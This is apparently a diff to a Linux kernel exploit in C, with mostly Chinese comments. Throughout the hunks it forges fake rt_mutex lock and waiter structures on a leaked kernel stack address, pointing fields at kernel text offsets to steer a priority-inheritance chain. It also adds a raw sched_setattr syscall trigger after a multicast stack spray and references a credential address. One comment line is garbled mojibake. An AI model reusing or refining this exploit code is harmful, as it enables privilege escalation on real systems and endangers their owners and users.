@@ -1879,33 +1879,6 @@ static void stamp_waiter(void)
      * zeroing it made wake_up_process(NULL) -> pi_lock fault. */
     *(uint64_t *)(buf + STAMP_OFF(0x20))    = g_task;
     }
-    if (getenv("G12_CLEAN1")) {  /* \u2605A235: \u8bbe\u8ba1\u597d\u7684\u5e72\u51c0\u9000\u51fa\u914d\u65b9 \u2014\u2014 \u8ba9\u94fe\u5728 [12] \u7ed3\u675f\uff08\u4e0d wake\u3001\u4e0d\u52a8 pi_tree\uff09
-                                  * lock@buf+0x00(wait_lock/rb_root/leftmost/owner)
-                                  * X(fake waiter)@buf+0x30 : prio=50 < waiter 110 \u21d2 \u63d2\u5230 X \u53f3\u4fa7\uff0cleftmost \u4fdd\u6301 X
-                                  * waiter@buf+0x80 : pc/right/left/task/lock/prio */
-        uint64_t _bufa = g_stack_base + 0x3c60UL;
-        uint64_t _Xa   = _bufa + 0x30UL;
-        uint64_t _lk   = _bufa;
-        *(uint64_t *)(buf + 0x00) = 0;          /* wait_lock            */
-        *(uint64_t *)(buf + 0x10) = _Xa;        /* waiters.rb_root      */
-        *(uint64_t *)(buf + 0x18) = _Xa;        /* waiters.rb_leftmost  */
-        *(uint64_t *)(buf + 0x20) = g_task;     /* owner = main \u7684 task */
-        *(uint64_t *)(buf + 0x30) = 0;          /* X.tree_entry.pc      */
-        *(uint64_t *)(buf + 0x38) = 0;          /* X.rb_right           */
-        *(uint64_t *)(buf + 0x40) = 0;          /* X.rb_left            */
-        *(uint64_t *)(buf + 0x68) = _lk;        /* X.lock               */
-        *(uint32_t *)(buf + 0x70) = 50;         /* X.prio               */
-        *(uint64_t *)(buf + 0x80) = g_pc;       /* waiter.tree.pc       */
-        *(uint64_t *)(buf + 0x88) = g_right;    /* waiter.tree.rb_right */
-        *(uint64_t *)(buf + 0x90) = 0;          /* waiter.tree.rb_left  */
-        *(uint64_t *)(buf + 0x98) = 0;          /* waiter.pi_tree.pc    */
-        *(uint64_t *)(buf + 0xa0) = 0;
-        *(uint64_t *)(buf + 0xa8) = 0;
-        *(uint64_t *)(buf + 0xb0) = 0;          /* waiter.task (\u4e0d\u4f1a\u7528) */
-        *(uint64_t *)(buf + 0xb8) = _lk;        /* waiter.lock          */
-        *(uint32_t *)(buf + 0xc0) = 110;        /* waiter.prio          */
-        *(uint64_t *)(buf + 0xc8) = 0;          /* deadline             */
-    }
     if (getenv("G12_LM2")) {   /* \u2605A219: \u5047\u9501\u5728 buf+0xd0 \u65f6\uff0cleftmost@lk+0x18 = buf+0xe8 = STAMP_OFF(0x68) */
         *(uint64_t *)(buf + STAMP_OFF(0x68)) = g_stack_base + 0x3ce0UL;
     }
@@ -2089,6 +2062,37 @@ static void stamp_waiter(void)
     /* 2157/★2190：family/interface 字段已在本函数开头写好，这里不再重复写
      * （重复写会把 STAMP_OFF(W_RIGHT) 的低 2 字节覆盖掉）。 */
     /* â2610: å IP_ADD_MEMBERSHIP å¥ç»ï¼å¦å ip_mc_source() ç´æ¥ -EADDRNOTAVAIL(99) */
+    if (getenv("G12_CLEAN1")) {  /* \u2605A235: \u8bbe\u8ba1\u597d\u7684\u5e72\u51c0\u9000\u51fa\u914d\u65b9 \u2014\u2014 \u8ba9\u94fe\u5728 [12] \u7ed3\u675f\uff08\u4e0d wake\u3001\u4e0d\u52a8 pi_tree\uff09
+                                  * lock@buf+0x00(wait_lock/rb_root/leftmost/owner)
+                                  * X(fake waiter)@buf+0x30 : prio=50 < waiter 110 \u21d2 \u63d2\u5230 X \u53f3\u4fa7\uff0cleftmost \u4fdd\u6301 X
+                                  * waiter@buf+0x80 : pc/right/left/task/lock/prio */
+        uint64_t _bufa = g_stack_base + 0x3c60UL;
+        uint64_t _Xa   = _bufa + 0x30UL;
+        uint64_t _lk   = _bufa;
+        *(uint64_t *)(buf + 0x00) = 0;          /* wait_lock            */
+        *(uint64_t *)(buf + 0x10) = _Xa;        /* waiters.rb_root      */
+        *(uint64_t *)(buf + 0x18) = _Xa;        /* waiters.rb_leftmost  */
+        *(uint64_t *)(buf + 0x20) = g_task;     /* owner = main \u7684 task */
+        *(uint64_t *)(buf + 0x30) = 0;          /* X.tree_entry.pc      */
+        *(uint64_t *)(buf + 0x38) = 0;          /* X.rb_right           */
+        *(uint64_t *)(buf + 0x40) = 0;          /* X.rb_left            */
+        *(uint64_t *)(buf + 0x68) = _lk;        /* X.lock               */
+        *(uint32_t *)(buf + 0x70) = 50;         /* X.prio               */
+        *(uint64_t *)(buf + 0x80) = g_pc;       /* waiter.tree.pc       */
+        *(uint64_t *)(buf + 0x88) = g_right;    /* waiter.tree.rb_right */
+        *(uint64_t *)(buf + 0x90) = 0;          /* waiter.tree.rb_left  */
+        *(uint64_t *)(buf + 0x98) = 0;          /* waiter.pi_tree.pc    */
+        *(uint64_t *)(buf + 0xa0) = 0;
+        *(uint64_t *)(buf + 0xa8) = 0;
+        { uint64_t _zp = g_text + 0x2462100UL;    /* A260: empty_zero_page+0x100（映射且 state=0 ⇒ ttwu 立即返回）*/
+          *(uint64_t *)(buf + 0xb0) = _zp;        /* waiter.task */
+          *(uint64_t *)(buf + 0x20) = _zp;        /* lk.owner（若非零，[9] 直接跳过 wake）*/
+          *(uint64_t *)(buf + 0x18) = _zp;        /* A261: 若 owner 实际在 lk+0x18，这里也必须是"安全指针" */ }
+        *(uint64_t *)(buf + 0xb8) = _lk;        /* waiter.lock          */
+        *(uint32_t *)(buf + 0xc0) = 110;        /* waiter.prio          */
+        *(uint64_t *)(buf + 0xc8) = 0;          /* deadline             */
+    }
+
     if (getenv("G12_FAM2")) {   /* A256: 在所有 payload 写入之后，强制把 gsr_source 的 family/src 写回合法值
                                  * ⇒ 用于判别 "-99/合法" 两种情况下拷贝是否落地；src 值由 G12_SRC32 指定 */
         *(uint16_t *)(buf + 0x88) = AF_INET;
@@ -2312,10 +2316,20 @@ static void *w_thr(void *a)
     /* no syscall between the requeue and the deliberate stack write */
     waitv(&g_stamp_go);
     stamp_waiter();
-    { char _b[96]; snprintf(_b, sizeof _b, "stamp-ret=%d rr=%d errno=%d sb=%#llx cred=%#llx",
-                            g_stamp_ret, g_stamp_rr, g_stamp_errno,
-                            (unsigned long long)g_stack_base,
-                            (unsigned long long)g_cred_addr); mark(_b); }   /* A249 */
+    /* A259: **stamp 之后绝不能有任何 syscall**（mark=open/write/fsync 会覆盖刚涂的栈区）
+     * 需要看返回值时显式开 G12_STAMP_MARK=1（仅调试，会破坏喷涂） */
+    if (getenv("G12_STAMP_MARK")) { char _b[96]; snprintf(_b, sizeof _b,
+            "stamp-ret=%d rr=%d errno=%d sb=%#llx", g_stamp_ret, g_stamp_rr, g_stamp_errno,
+            (unsigned long long)g_stack_base); mark(_b); }
+    if (getenv("G12_SELF_TRIG2")) {   /* A258: MCAST 喷涂后由 W 自己触发链 ⇒ 崩溃 dump 的是 W 的栈 */
+        struct { unsigned int size, policy; unsigned long long flags; int nice;
+                 unsigned int priority; unsigned long long rt, dl, period; } _sa2;
+        memset(&_sa2, 0, sizeof _sa2);
+        _sa2.size = (unsigned int)sizeof _sa2; _sa2.policy = 3; _sa2.nice = 19;
+        errno = 0;
+        { long _rr = syscall(274, tid_of(), &_sa2, 0);
+          if (_rr) { } }
+    }
     g_w_stamped = 1;
     __sync_synchronize();
     /* ★2603: G12_FAST_TRIG=1 —— stamp 完成后立刻触发 H_B，
